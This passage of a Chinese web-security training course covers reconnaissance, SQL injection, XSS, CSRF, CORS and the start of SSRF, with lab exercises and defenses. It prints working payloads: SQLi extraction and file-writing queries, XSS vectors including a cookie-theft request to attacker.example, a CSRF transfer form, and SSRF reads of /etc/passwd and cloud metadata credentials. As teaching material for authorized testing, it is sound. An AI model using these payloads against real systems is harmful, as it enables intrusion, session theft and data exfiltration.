+<ol><li><strong>观察流量</strong>:F12 → Network,登录任意网站(用自己的测试账号),找到登录请求,记录:方法、请求体、响应里的 Cookie/Set-Cookie。</li><li><strong>命令行 HTTP</strong>:<code>curl -v https://httpbin.org/get</code>,看懂输出里的每一行。</li><li><strong>JWT 解码</strong>:找一个使用 JWT 的站点(或自己用 Flask-JWT 写一个),解码其 payload。</li><li><strong>改包初体验</strong>:DVWA 随便功能点一下,用 Burp Repeater 把 GET 改成 POST 再发,观察行为差异。</li></ol>
+<h3>自测清单</h3>
+<ul class="chklist"><li class="chk"><input type="checkbox"><span>能手写完整的 HTTP 请求并说清每部分作用</span></li><li class="chk"><input type="checkbox"><span>能解释"浏览器为什么会自动带 Cookie,这导致了什么漏洞"</span></li><li class="chk"><input type="checkbox"><span>能解码一个 JWT 并说出哪部分可被篡改</span></li><li class="chk"><input type="checkbox"><span>能说出同源策略的三要素</span></li><li class="chk"><input type="checkbox"><span>看到一段编码数据能判断是什么编码并解码</span></li></ul>
+</section>
+<section class="lesson" id="lesson-02">
+<h3>学习目标</h3>
+<ul><li>建立"攻击面 = 资产 × 功能"的思维</li><li>掌握被动与主动信息收集的完整手段</li><li>能对一个授权目标输出一份资产清单</li></ul>
+<hr>
+<h3>一、为什么信息收集决定成败</h3>
+<p>漏洞挖掘的第一性问题:<strong>你测的东西越多、越偏,发现漏洞的概率越大。</strong></p>
+<pre><code class="lang-txt">攻击面 = 资产数量 × 每个资产的功能数 × 资产的"边缘程度"
+         (子域/端口/APP) (接口/参数/流程)  (老系统/测试环境/新上线)</code></pre>
+<p>赏金猎人里公认的规律:<strong>大厂的冷门子域、老系统、刚上线的活动页,比主站容易出洞</strong>。</p>
+<hr>
+<h3>二、被动信息收集(不接触目标服务器)</h3>
+<h4>2.1 域名与归属</h4>
+<div class="tbl"><table><thead><tr><th>手段</th><th>工具/入口</th><th>得到什么</th></tr></thead><tbody><tr><td>WHOIS</td><td>whois 命令 / 站长工具</td><td>注册人、邮箱、注册商</td></tr><tr><td>ICP 备案</td><td>beian.miit.gov.cn、站长之家</td><td>备案主体 → 关联域名</td></tr><tr><td>证书透明度</td><td>crt.sh</td><td>子域名列表(子域 SSL 证书都会被记录)</td></tr><tr><td>搜索引擎语法</td><td>Google/Bing dork</td><td>暴露的文件、后台、报错页</td></tr></tbody></table></div>
+<h4>2.2 证书透明度示例</h4>
+<pre><code class="lang-txt">https://crt.sh/?q=%.example.com</code></pre>
+<p><code>%</code> 是通配符,能列出所有签发过证书的子域,常有意外收获(如 <code>test-</code>、<code>dev-</code>、<code>old-</code>、<code>uat</code> 开头的域)。</p>
+<h4>2.3 搜索引擎 Dork 常用语法</h4>
+<pre><code class="lang-txt">site:example.com                    # 站内页面
+site:example.com inurl:admin        # 后台路径
+site:example.com filetype:pdf       # 文件
+"example.com" password OR apikey    # 疑似敏感信息(谨慎判断)
+site:github.com "example.com" .env  # 代码托管泄露</code></pre>
+<blockquote>注意:dork 结果若指向真实厂商的敏感数据,只记录位置用于报告,<strong>不要下载和传播内容</strong>。</blockquote>
+<h4>2.4 JS 文件挖接口(现代挖洞必备)</h4>
+<p>SPA 的 JS bundle 里常有:</p>
+<ul><li>未公开的 API 路径(<code>/api/v2/internal/...</code>)</li><li>硬编码的 AK/SK、第三方 key</li><li>注释掉的调试功能</li></ul>
+<p>工具:浏览器 F12 → Sources;或用 <code>LinkFinder</code>、<code>JSFinder</code> 自动提取。</p>
+<h4>2.5 历史存档</h4>
+<p>Wayback Machine(web.archive.org):查看被删除的页面、老接口路径 —— 删掉的页面往往还在线。</p>
+<hr>
+<h3>三、主动信息收集(会接触目标,仅在授权下做)</h3>
+<h4>3.1 端口扫描(Nmap)</h4>
+<pre><code class="lang-bash">nmap -sV -sC -p- -T4 target.com        # 全端口 + 服务版本 + 默认脚本
+nmap -sV -p 80,443,8080,8443 target.com
+nmap --script http-title -p80 target.com/24   # 批量看标题</code></pre>
+<h4>3.2 子域枚举</h4>
+<pre><code class="lang-bash">subfinder -d example.com -silent        # 被动API聚合
+amass enum -d example.com               # 更全但更慢</code></pre>
+<p>组合拳:<code>subfinder → httpx 存活探测 → 截图/标题</code>。</p>
+<h4>3.3 存活与指纹</h4>
+<pre><code class="lang-bash">httpx -l subdomains.txt -title -tech-detect -status-code</code></pre>
+<p>浏览器插件 Wappalyzer 看单个站点;指纹识别帮助判断用什么历史漏洞库。</p>
+<h4>3.4 目录与文件爆破</h4>
+<pre><code class="lang-bash">dirsearch -u https://target.com -w /path/to/wordlist
+ffuf -u https://target.com/FUZZ -w /usr/share/wordlists/dirb/common.txt -mc 200,301,302,403</code></pre>
+<p>字典推荐 <strong>SecLists</strong>(github.com/danielmiessler/SecLists)。<br>关注:<code>/.git</code>、<code>/.env</code>、<code>/backup</code>、<code>/admin</code>、<code>/swagger</code>、<code>/api/docs</code>、<code>/actuator</code>。</p>
+<h4>3.5 参数挖掘</h4>
+<pre><code class="lang-bash">arjun -u https://target.com/api/user     # 隐藏参数</code></pre>
+<p>Burp 插件 Param Miner 同类功能。隐藏参数(如 <code>debug=true</code>、<code>isAdmin=1</code>)常直接改变业务逻辑。</p>
+<h4>3.6 空间测绘引擎(国内常用)</h4>
+<div class="tbl"><table><thead><tr><th>引擎</th><th>特点</th></tr></thead><tbody><tr><td>FOFA</td><td>语法:<code>domain="example.com"</code>,可按资产指纹搜</td></tr><tr><td>Hunter(鹰图)</td><td>类似,国内资产覆盖好</td></tr><tr><td>Quake(360)</td><td>类似</td></tr><tr><td>Shodan</td><td>国际资产、工控/物联网设备多</td></tr></tbody></table></div>
+<blockquote>只用于资产发现与梳理,直接对结果中的他人资产发起攻击是违法的。</blockquote>
+<h4>测绘引擎查询语法示例(以 FOFA 为例)</h4>
+<pre><code class="lang-txt">domain="example.com"                        # 该域名的所有资产
+domain="example.com" &amp;&amp; status_code="200"    # 组合条件:仅存活
+body="后台管理" &amp;&amp; domain="example.com"       # 页面内容含"后台管理"
+title="登录" &amp;&amp; domain="example.com"          # 标题含"登录"的站点</code></pre>
+<p>Hunter、Quake 字段名不同但思路一致,进引擎后查一遍文档即可触类旁通。先用一个小目标把语法练熟,再用于正式资产梳理。</p>
+<h3>实战演示:一次完整侦察(示例:testphp.vulnweb.com,公开授权测试站)</h3>
+<p>下面每一步都写清「命令 + 你应该看到什么」,照着跑一遍就会了。</p>
+<h4>第 1 步:归属确认</h4>
+<pre><code class="lang-bash">whois vulnweb.com</code></pre>
+<p>关注:注册商、注册时间、邮箱。目的不是情报本身,而是养成"先确认目标是谁的、是否在授权范围"的习惯。</p>
+<h4>第 2 步:证书透明度收集子域</h4>
+<p>浏览器打开 <code>https://crt.sh/?q=%25.vulnweb.com</code>(注意 <code>%</code> 在 URL 里要写成 <code>%25</code>)。</p>
+<p>预期看到:一张证书记录表,每条都有子域名 —— 把 Name 列全部抄下来去重,这就是你的第一份子域清单。</p>
+<h4>第 3 步:存活探测与指纹</h4>
+<pre><code class="lang-bash">echo "testphp.vulnweb.com" &gt; subs.txt
+httpx -l subs.txt -title -tech-detect -status-code</code></pre>
+<p>预期输出(节选):</p>
+<pre><code class="lang-txt">http://testphp.vulnweb.com [200] [Acunetix Web Vulnerability Scanner Test Site] [nginx]</code></pre>
+<p>读法:状态码 200 = 存活;标题告诉你这是个什么站;nginx 是中间件指纹 —— 三项都会写进资产清单。</p>
+<h4>第 4 步:目录爆破</h4>
+<pre><code class="lang-bash">dirsearch -u http://testphp.vulnweb.com -w /usr/share/seclists/Discovery/Web-Content/common.txt</code></pre>
+<p>预期会命中一批路径,典型如 <code>/admin</code>(跳转登录)、<code>/phpinfo.php</code>(信息泄露)、<code>/search.php</code>、<code>/cart.php</code>。每一条都记录:路径 + 状态码 + 一句话备注(它可能是哪类功能)。</p>
+<h4>第 5 步:敏感路径手工检查</h4>
+<p>逐个访问:<code>/.git</code>、<code>/.env</code>、<code>/backup/</code>、<code>/swagger</code>、<code>/api/docs</code>、<code>/actuator</code>,记录状态码。403 与 404 都要记 —— 403 常代表"存在但被挡",后面想绕过(第 01 课的技巧)。</p>
+<h4>第 6 步:产出资产清单</h4>
+<div class="tbl"><table><thead><tr><th>资产</th><th>状态码</th><th>指纹/标题</th><th>值得关注</th></tr></thead><tbody><tr><td>testphp.vulnweb.com</td><td>200</td><td>nginx / 测试商城站</td><td>search.php(搜索功能→注入点候选)、admin(后台)</td></tr><tr><td>/phpinfo.php</td><td>200</td><td>PHP 信息页</td><td>泄露绝对路径、环境变量</td></tr></tbody></table></div>
+<p>这就是交给"下一步测试(第 03 课开始)"的输入。整个流程在真实目标上同样适用,唯一区别是:真实目标必须先确认授权。</p>
+<hr>
+<h3>四、标准流程(可直接照做)</h3>
+<pre><code class="lang-txt">1. 确定根域名与 Scope            ← 从授权/SRC范围页
+2. 子域枚举(被动为主)            ← subfinder + crt.sh + 测绘引擎
+3. 存活探测 + 指纹识别            ← httpx
+4. 每个存活资产:目录爆破 + JS分析
+5. 敏感路径检查(.git/.env/swagger)
+6. 去重、按优先级排序             ← 功能多的、冷门的、老的优先
+7. 输出资产清单(表格)</code></pre>
+<hr>
+<h3>动手实验</h3>
+<blockquote><strong>目标</strong>:只为练习,选用明确允许测试的站点,如 PortSwigger 练习站 <code>vulnweb.com</code>(Acunetix 官方公开测试站),或在本地搭建的站点。</blockquote>
+<ol><li>对 <code>testphp.vulnweb.com</code> 做完整流程:whois → 子域(vulnweb.com)→ httpx → dirsearch。</li><li>在本地 DVWA 站点上用 dirsearch 爆破,观察结果与实际路径的对应关系。</li><li>打开任意 SPA 站点(授权/自己搭的),F12 Sources 手工读 10 分钟 JS,列出发现的 API 路径。</li><li><strong>输出物</strong>:一页资产清单表格(资产 / IP / 端口 / 指纹 / 标题 / 备注)。</li></ol>
+<h3>自测清单</h3>
+<ul class="chklist"><li class="chk"><input type="checkbox"><span>能区分被动与主动信息收集,并说出各自风险</span></li><li class="chk"><input type="checkbox"><span>能用 crt.sh 和 subfinder 列出子域</span></li><li class="chk"><input type="checkbox"><span>能用 dirsearch/ffuf + SecLists 做目录爆破</span></li><li class="chk"><input type="checkbox"><span>知道去哪里找 JS 中的隐藏接口</span></li><li class="chk"><input type="checkbox"><span>能产出一份结构化资产清单</span></li></ul>
+</section>
+<section class="lesson" id="lesson-03">
+<h3>学习目标</h3>
+<ul><li>理解注入产生的根源(字符串拼接)</li><li>掌握联合查询、报错、布尔盲注、时间盲注四种手工手法</li><li>会用 sqlmap,但<strong>先会手工</strong></li><li>理解防御为何有效</li></ul>
+<hr>
+<h3>一、原理:数据变成了代码</h3>
+<p>服务端把用户输入<strong>直接拼接</strong>进 SQL:</p>
+<pre><code class="lang-php">// 危险写法
+$sql = "SELECT * FROM users WHERE id = '" . $_GET['id'] . "'";</code></pre>
+<p>输入 <code>id=1' OR '1'='1</code> 后,SQL 变成:</p>
+<pre><code class="lang-sql">SELECT * FROM users WHERE id = '1' OR '1'='1'
+-- 恒真条件,返回所有用户</code></pre>
+<p><strong>本质:用户输入被当作 SQL 语法执行了。</strong> 这也是所有注入类漏洞(命令注入、SSTI)的共同模型。</p>
+<hr>
+<h3>二、判断注入点</h3>
+<p>对可疑参数(尤其数字、搜索、排序参数)依次测试:</p>
+<div class="tbl"><table><thead><tr><th>测试输入</th><th>目的</th></tr></thead><tbody><tr><td><code>'</code>(单引号)</td><td>触发 SQL 语法错误 → 页面报错/异常/500</td></tr><tr><td><code>1' and '1'='1</code> vs <code>1' and '1'='2</code></td><td>两次结果不同 → 可布尔判断</td></tr><tr><td><code>1 and 1=1</code> vs <code>1 and 1=2</code></td><td>数字型同上</td></tr><tr><td><code>1' and sleep(5)-- -</code></td><td>响应延迟 5 秒 → 时间盲注成立</td></tr></tbody></table></div>
+<p>区分类型:</p>
+<ul><li><strong>数字型</strong>:<code>WHERE id=1</code>,直接跟 <code>and 1=2</code></li><li><strong>字符型</strong>:<code>WHERE id='1'</code>,需要先闭合引号</li></ul>
+<hr>
+<h3>三、四种手工手法</h3>
+<p>以下示例基于靶场环境(DVWA / sqli-labs)。</p>
+<h4>3.1 联合查询(union select)</h4>
+<pre><code class="lang-sql">-- 第1步:猜列数(order by 二分)
+1' order by 3-- -        -- 报错则列数&lt;3
+1' order by 2-- -        -- 正常 → 2列
+
+-- 第2步:确认回显位
+1' union select 1,2-- -
+
+-- 第3步:取数据(information_schema 是 MySQL 元数据库)
+1' union select version(),database()-- -
+1' union select table_name,2 from information_schema.tables where table_schema=database()-- -
+1' union select column_name,2 from information_schema.columns where table_name='users'-- -
+1' union select user,password from users-- -</code></pre>
+<h4>3.2 报错注入(无回显位但有报错时)</h4>
+<pre><code class="lang-sql">-- extractvalue / updatexml 利用 XPath 报错回显
+1' and extractvalue(1,concat(0x7e,(select database())))-- -
+1' and updatexml(1,concat(0x7e,(select version())),1)-- -</code></pre>
+<p>原理:concat 出的字符串不是合法 XPath → 报错信息里带出查询结果(长度受限约 32 字符,可用 <code>substr</code> 分段)。</p>
+<h4>3.3 布尔盲注(页面只有"正常/异常"两种状态)</h4>
+<pre><code class="lang-sql">-- 逐字符猜:数据库长度
+1' and length(database())=1-- -
+-- 逐字符猜:第一个字符的 ASCII
+1' and ascii(substr(database(),1,1))=100-- -</code></pre>
+<p>手工太慢 → 写脚本二分,或直接用 sqlmap。</p>
+<h4>3.4 时间盲注(连页面差异都没有)</h4>
+<pre><code class="lang-sql">1' and if(ascii(substr(database(),1,1))=100,sleep(5),0)-- -</code></pre>
+<p>通过响应时间判断条件真假。</p>
+<h4>3.5 补充:堆叠与写文件(MySQL,受配置限制)</h4>
+<pre><code class="lang-sql">1'; select ...-- -                        # 堆叠查询(取决于驱动是否支持)
+1' union select '&lt;?php phpinfo();?&gt;' into outfile '/var/www/html/shell.php'-- -</code></pre>
+<p>写文件需要 <code>secure_file_priv</code> 允许且有写权限 →靶场常见,实战中多半被禁。</p>
+<hr>
+<h3>四、sqlmap(先手工后工具)</h3>
+<pre><code class="lang-bash"># 基本流程
+sqlmap -u "http://127.0.0.1/vuln.php?id=1" --batch          # 自动探测
+sqlmap -u "..." --dbs                                       # 列库
+sqlmap -u "..." -D webdb --tables                           # 列表
+sqlmap -u "..." -D webdb -T users --dump                    # 导出数据(仅限靶场!)
+
+# 带 Cookie/POST(绝大多数实战场景)
+sqlmap -u "http://127.0.0.1/login" --data="u=admin&amp;p=1" --cookie="PHPSESSID=xxx" --batch
+
+# tamper 脚本(绕过简单过滤,学习用)
+sqlmap -u "..." --tamper=space2comment --batch</code></pre>
+<blockquote>⚠️ <code>--dump</code> 会拖取真实数据,<strong>只在靶场使用</strong>;真实授权测试中证明漏洞存在即止,导出仅必要的少量数据用于证明影响。</blockquote>
+<hr>
+<h3>五、WAF/过滤常见绕过思路(学习向)</h3>
+<div class="tbl"><table><thead><tr><th>过滤</th><th>绕过思路示例</th></tr></thead><tbody><tr><td>空格过滤</td><td><code>/**/</code>、<code>%09</code>(Tab)、括号嵌套</td></tr><tr><td>大小写敏感过滤关键字</td><td><code>SeLeCt</code>、<code>uNIoN</code></td></tr><tr><td>单引号处理</td><td>十六进制字符串 <code>0x61646d696e</code> 代替 <code>'admin'</code></td></tr><tr><td>过滤 <code>and/or</code></td><td><code>&amp;&amp;</code>、`</td><td></td><td>`</td></tr><tr><td>等价函数</td><td><code>mid()</code> 替代 <code>substr()</code>,<code>user()</code> 替代 <code>current_user()</code></td></tr><tr><td>编码差异</td><td>双重 URL 编码(利用解析层次差异)</td></tr></tbody></table></div>
+<p>核心思想:<strong>同一语义有无穷种语法表达,过滤一种就换另一种。</strong></p>
+<hr>
+<h3>六、防御(为什么有效)</h3>
+<div class="tbl"><table><thead><tr><th>防御</th><th>原理</th></tr></thead><tbody><tr><td><strong>预编译/参数化(根治)</strong></td><td>SQL 结构先编译好,数据只作纯文本填入,永远不解析为语法</td></tr><tr><td>ORM</td><td>底层参数化</td></tr><tr><td>输入校验</td><td>白名单(如 id 只允许数字)</td></tr><tr><td>最小权限数据库账号</td><td>即使注入也拿不到更多数据</td></tr><tr><td>不向用户回显详细报错</td><td>减少报错注入与信息收集面</td></tr></tbody></table></div>
+<pre><code class="lang-java">// 正确示例
+PreparedStatement ps = conn.prepareStatement("SELECT * FROM users WHERE id = ?");
+ps.setInt(1, userId);</code></pre>
+<hr>
+<h3>动手实验</h3>
+<ol><li><strong>sqli-labs</strong>(推荐主练场,Docker 部署:<code>docker run -d -p 8080:80 acgpiano/sqli-labs</code>):</li></ol>
+<ul><li>Less-1~3:GET 字符型联合查询</li><li>Less-5、6:布尔/报错注入</li><li>Less-8~10:盲注</li><li>Less-11、12:POST 注入(登录框)</li><li>每关先手工再 sqlmap 验证</li></ul>
+<ol><li><strong>DVWA</strong> SQL Injection:low 手工联合查询拿库;medium 抓包改 id 参数;impossible 阅读源码,理解预编译为什么安全。</li><li><strong>PortSwigger Web Security Academy</strong> → SQL injection 全部 labs(免费,质量极高,必做)。</li><li>写一个 Python 布尔盲注脚本(输入注入点模板,自动跑出数据库名)。</li></ol>
+<h3>自测清单</h3>
+<ul class="chklist"><li class="chk"><input type="checkbox"><span>能解释"数据变代码"这一注入本质</span></li><li class="chk"><input type="checkbox"><span>能对未知注入点独立判断类型(数字/字符/搜索型)</span></li><li class="chk"><input type="checkbox"><span>能手工完成联合查询取库-表-列-数据全过程</span></li><li class="chk"><input type="checkbox"><span>能说出盲注两种手法的区别与适用场景</span></li><li class="chk"><input type="checkbox"><span>能解释预编译为什么能根治注入</span></li></ul>
+</section>
+<section class="lesson" id="lesson-04">
+<h3>学习目标</h3>
+<ul><li>掌握 XSS 三种类型与上下文逃逸方法</li><li>理解 XSS 的真实危害与利用链</li><li>掌握 CSRF 原理、利用与防御</li><li>会检测点击劫持与 CORS 配置错误</li></ul>
+<hr>
+<h3>一、XSS(Cross-Site Scripting)</h3>
+<h4>1.1 三种类型</h4>
+<div class="tbl"><table><thead><tr><th>类型</th><th>特征</th><th>示例场景</th></tr></thead><tbody><tr><td><strong>反射型</strong></td><td>输入→立即回显在响应里,需诱导点击</td><td>搜索框 <code>?q=&lt;script&gt;...</code></td></tr><tr><td><strong>存储型</strong></td><td>输入被存库,所有访问者触发</td><td>留言板、评论、昵称</td></tr><tr><td><strong>DOM 型</strong></td><td>纯前端:JS 把不可信数据写进 DOM</td><td><code>location.hash</code> → <code>innerHTML</code></td></tr></tbody></table></div>
+<p>DOM 型的模型:<strong>source</strong>(不可信输入:<code>location.*</code>、<code>document.referrer</code>)→ <strong>sink</strong>(危险输出:<code>innerHTML</code>、<code>eval</code>、<code>document.write</code>、<code>jQuery $(...)</code>)。</p>
+<h4>1.2 基本 payload(靶场学习用)</h4>
+<pre><code class="lang-html">&lt;script&gt;alert(1)&lt;/script&gt;
+&lt;img src=x onerror=alert(1)&gt;          &lt;!-- 标签被过滤时的替代 --&gt;
+&lt;svg onload=alert(1)&gt;
+&lt;a href="javascript:alert(1)"&gt;click&lt;/a&gt;
+" onmouseover="alert(1)               &lt;!-- 逃出属性上下文 --&gt;
+';alert(1)//                          &lt;!-- 逃出 JS 字符串上下文 --&gt;</code></pre>
+<h4>1.3 上下文逃逸(核心方法论)</h4>
+<p>先看输入被输出到了什么位置,再决定怎么逃:</p>
+<div class="tbl"><table><thead><tr><th>输出位置</th><th>逃逸方法</th></tr></thead><tbody><tr><td>HTML 标签之间</td><td>直接提交 <code>&lt;img src=x onerror=...&gt;</code>(若 <code>&lt;script&gt;</code> 被过滤)</td></tr><tr><td>HTML 属性值内</td><td>先用 <code>"</code> 或 <code>'</code> 闭合属性,再注入事件属性</td></tr><tr><td>JS 字符串内</td><td>用 <code>'</code>/<code>"</code> 闭合字符串,<code>;alert(1)//</code> 收尾</td></tr><tr><td>HTML 注释内</td><td><code>--&gt;</code> 闭合注释</td></tr><tr><td>标签名内</td><td><code>&gt;&lt;img src=x onerror=...&gt;</code> 先闭合原标签</td></tr></tbody></table></div>
+<h4>1.4 常见过滤与绕过思路</h4>
+<div class="tbl"><table><thead><tr><th>过滤</th><th>思路</th></tr></thead><tbody><tr><td>过滤 <code>&lt;script&gt;</code></td><td><code>&lt;img onerror&gt;</code>、<code>&lt;svg onload&gt;</code>、<code>&lt;iframe srcdoc&gt;</code></td></tr><tr><td>全局大小写过滤</td><td><code>&lt;ScRiPt&gt;</code>(若只匹配小写)</td></tr><tr><td>双写检测</td><td><code>&lt;scr&lt;script&gt;ipt&gt;</code>(替换后重新拼出关键字)</td></tr><tr><td>编码过滤</td><td>HTML 实体/Unicode 变体,利用解码顺序差异</td></tr><tr><td>事件属性过滤</td><td><code>&lt;a href="javascript:..."&gt;</code>、<code>&lt;form action=...&gt;</code></td></tr><tr><td>CSP</td><td>看 <code>script-src</code>:是否有 <code>unsafe-inline</code>、能否利用白名单域上的 JSONP/文件上传</td></tr></tbody></table></div>
+<h4>1.5 XSS 的真实危害(不只是弹窗)</h4>
+<pre><code class="lang-js">// 1. 窃取 Cookie(没有 HttpOnly 时)
+new Image().src = "//attacker.example/collect?c=" + document.cookie;
+
+// 2. 以受害者身份发请求(绕过 CSRF token —— 读页面里的 token 再提交)
+fetch("/api/transfer", {method:"POST", body:...});
+
+// 3. 键盘记录、钓鱼页面替换、蠕虫传播(存储型+自复制)</code></pre>
+<ul><li>盲打 XSS:在后台/管理端才回显的位置(如工单内容、User-Agent 日志页)插入 payload,用 XSS 平台(如自建 blxss 或 beef-xss)接收回调。</li><li>BeEF:浏览器利用框架,学习用了解即可。</li></ul>
+<h4>1.6 防御(面试必考)</h4>
+<div class="tbl"><table><thead><tr><th>层</th><th>措施</th></tr></thead><tbody><tr><td>输出编码</td><td>按上下文:HTML 实体 / 属性编码 / JS 编码 / URL 编码(<strong>不同位置用不同转义</strong>)</td></tr><tr><td>输入校验</td><td>白名单辅助,但不能替代输出编码</td></tr><tr><td>HttpOnly Cookie</td><td>JS 读不到 Cookie,偷会话失效</td></tr><tr><td>CSP</td><td><code>Content-Security-Policy: default-src 'self'; script-src 'self'</code> 限制脚本来源</td></tr><tr><td>框架</td><td>React/Vue 默认转义;<code>dangerouslySetInnerHTML</code>/<code>v-html</code> 是雷区</td></tr><tr><td>模板引擎</td><td>开启自动转义(如 Jinja2 默认)</td></tr></tbody></table></div>
+<hr>
+<h3>二、CSRF(跨站请求伪造)</h3>
+<h4>2.1 原理</h4>
+<p>浏览器<strong>自动携带 Cookie</strong> 发请求。恶意网站 A 让你的浏览器向 B 站发请求,带上你在 B 站的登录态:</p>
+<pre><code class="lang-html">&lt;!-- 放在攻击者网站的自动提交表单 --&gt;
+&lt;form action="https://bank.example/transfer" method="POST"&gt;
+  &lt;input type="hidden" name="to" value="attacker"&gt;
+  &lt;input type="hidden" name="amount" value="10000"&gt;
+&lt;/form&gt;
+&lt;script&gt;document.forms[0].submit();&lt;/script&gt;</code></pre>
+<p>成立条件:①关键操作全靠 Cookie 认证;②请求参数可预测;③服务端无二次校验。</p>
+<h4>2.2 检测方法(Burp)</h4>
+<ol><li>抓关键请求(改邮箱、改密码、转账)。</li><li>删除/篡改 CSRF token 和 Referer 再重放 → 仍成功则存在。</li><li>生成 CSRF POC(Burp 右键 Engagement → Generate CSRF PoC),用自己的另一浏览器会话验证。</li></ol>
+<h4>2.3 防御</h4>
+<div class="tbl"><table><thead><tr><th>防御</th><th>说明</th></tr></thead><tbody><tr><td>CSRF Token(随机、绑定会话、服务端校验)</td><td>标准做法</td></tr><tr><td>SameSite Cookie</td><td><code>SameSite=Lax/Strict</code>,现代浏览器默认 Lax</td></tr><tr><td>校验 Origin/Referer</td><td>辅助</td></tr><tr><td>敏感操作二次验证(密码/短信)</td><td>高危操作加一层</td></tr></tbody></table></div>
+<hr>
+<h3>三、点击劫持(Clickjacking)</h3>
+<p>用透明 <code>&lt;iframe&gt;</code> 叠在诱饵按钮上,诱导用户"点广告"实际点的是"删除账号/授权"。</p>
+<p><strong>检测</strong>:响应头是否有 <code>X-Frame-Options: DENY/SAMEORIGIN</code> 或 CSP <code>frame-ancestors</code>。<br><strong>利用</strong>:本地写一个 POC 页面验证。<br><strong>防御</strong>:<code>X-Frame-Options</code> + CSP <code>frame-ancestors 'none'</code>;敏感操作二次确认。</p>
+<hr>
+<h3>四、CORS 配置错误</h3>
+<h4>4.1 漏洞形态</h4>
+<p>服务端错误配置:</p>
+<pre><code class="lang-txt"># 把任意 Origin 反射回去 + 允许凭据
+Access-Control-Allow-Origin: https://evil.example   (原样反射请求的 Origin)
+Access-Control-Allow-Credentials: true</code></pre>
+<p>→ 攻击者网站可以用受害者 Cookie 跨域<strong>读取</strong>响应数据(正常 SOP 下不可读)。</p>
+<h4>4.2 检测方法(Burp)</h4>
+<ol><li>对 API 请求加 <code>Origin: https://evil.example</code> 重放。</li><li>观察响应是否:反射了该 Origin?<code>Allow-Credentials: true</code>?两者同时满足 = 高危。</li><li>变体:<code>Origin: https://evil.example</code> 不行时,试子域通配 <code>evil.target.com</code>(利用 <code>*.target.com</code> 信任)、<code>null</code> Origin。</li></ol>
+<h4>4.3 防御</h4>
+<p>白名单精确匹配 Origin;非必要不开 <code>Allow-Credentials</code>;不要反射 Origin。</p>
+<hr>
+<h3>动手实验</h3>
+<ol><li><strong>DVWA</strong> XSS(Reflected/Stored/DOM)low→high:每种过滤想清楚绕法再升级。</li><li><strong>PortSwigger XSS labs 必做清单</strong>:Reflected XSS into HTML context(多数标签被拦截)、Stored XSS into onclick event、DOM XSS in jQuery anchor href attribute、Exploiting cross-site scripting to steal cookies、CSP bypass。</li><li><strong>CSRF</strong>:DVWA CSRF low 关;PortSwigger CSRF labs(注意其中"token 不校验"与"token 仅校验值不绑定会话"两关的区别)。</li><li><strong>CORS</strong>:PortSwigger CORS labs 全做。</li><li>自建练习:用 Flask 写一个带 <code>innerHTML</code> 渲染 URL 参数的小页面,自己打出 DOM XSS。</li></ol>
+<h3>自测清单</h3>
+<ul class="chklist"><li class="chk"><input type="checkbox"><span>能区分三种 XSS 并各举一例</span></li><li class="chk"><input type="checkbox"><span>给定任意回显位置,能说出对应的逃逸思路</span></li><li class="chk"><input type="checkbox"><span>能解释 XSS 窃取会话与 CSRF 攻击的本质区别</span></li><li class="chk"><input type="checkbox"><span>能在 Burp 中检测一个 CSRF 与一个 CORS 错误配置</span></li><li class="chk"><input type="checkbox"><span>能说出 XSS 防御中"按上下文输出编码"的具体含义</span></li></ul>
+</section>
+<section class="lesson" id="lesson-05">
+<h3>学习目标</h3>
+<ul><li>掌握 SSRF 的产生场景、利用手法(内网探测、协议滥用、云元数据)与防御</li><li>掌握 XXE 有回显与无回显(OOB)利用</li><li>建立"服务端发起的请求/解析 = 新攻击面"的意识</li></ul>
+<hr>
+<h3>一、SSRF(Server-Side Request Forgery)</h3>
+<h4>1.1 原理</h4>
+<p>应用<strong>代替用户发起请求</strong>,而请求目标用户可控:</p>
+<pre><code class="lang-txt">用户 → 应用("帮我抓取这个URL的标题") → 应用 → http://攻击者指定的地址</code></pre>
+<p>服务端在内网里!它的身份比你(外网用户)值钱得多 —— 能访问内网服务、能拿到云主机凭据。</p>
+<h4>1.2 典型产生场景</h4>
+<div class="tbl"><table><thead><tr><th>场景</th><th>示例</th></tr></thead><tbody><tr><td>URL 预览</td><td>分享链接生成缩略图/摘要</td></tr><tr><td>网页导入/采集</td><td>"从URL导入"、"在线翻译网页"</td></tr><tr><td>Webhook</td><td>通知回调地址</td></tr><tr><td>文件处理</td><td>远程图片/文档导入、PDF 生成</td></tr><tr><td>编辑器</td><td>Markdown/img 标签加载远程资源</td></tr></tbody></table></div>
+<h4>1.3 利用手法(靶场学习)</h4>
+<p><strong>① 探测内网端口/服务</strong></p>
+<pre><code class="lang-txt">POST /fetch  url=http://127.0.0.1:6379/     # 通过响应差异/延迟判断端口
+url=http://192.168.1.10:8080/</code></pre>
+<p><strong>② file 协议读本地文件</strong></p>
+<pre><code class="lang-txt">url=file:///etc/passwd
+url=file:///C:/Windows/win.ini</code></pre>
+<p><strong>③ 云元数据(真实世界最高危形态)</strong></p>
+<pre><code class="lang-txt">url=http://169.254.169.254/latest/meta-data/iam/security-credentials/   # AWS
+url=http://100.100.100.200/latest/meta-data/                            # 阿里云</code></pre>
+<p>元数据服务会返回<strong>云主机临时凭据</strong> → 直接接管云资源。云厂商后来加了 IMDSv2(要求 header)防御。</p>
+<p><strong>④ gopher 协议打内网服务(高阶)</strong></p>
+<pre><code class="lang-txt">url=gopher://127.0.0.1:6379/_%0d%0a...   # 构造 Redis 命令写文件/写计划任务</code></pre>
+<p>gopher 可以封装任意 TCP 报文 → 与内网 Redis/MySQL/SMTP 交互。</p>
+<h4>1.4 绕过常见过滤(学习向)</h4>
+<div class="tbl"><table><thead><tr><th>过滤</th><th>绕过</th></tr></thead><tbody><tr><td>黑名单 <code>127.0.0.1</code></td><td><code>127.0.0.2</code>~<code>127.255.255.254</code>、<code>0.0.0.0</code>、<code>[::1]</code>、<code>2130706433</code>(十进制IP)、<code>0x7f000001</code>(十六进制)</td></tr><tr><td>只允许 http(s)</td><td>302 跳转(自己的服务器跳 file://)、DNS rebinding</td></tr><tr><td>白名单域名</td><td><code>http://白名单域名@127.0.0.1/</code>(URL 权限符混淆)、开放重定向链</td></tr><tr><td>校验 IP 与解析不一致</td><td>DNS rebinding:第一次解析返回合法 IP,第二次返回内网 IP</td></tr></tbody></table></div>
+<h4>1.5 防御</h4>
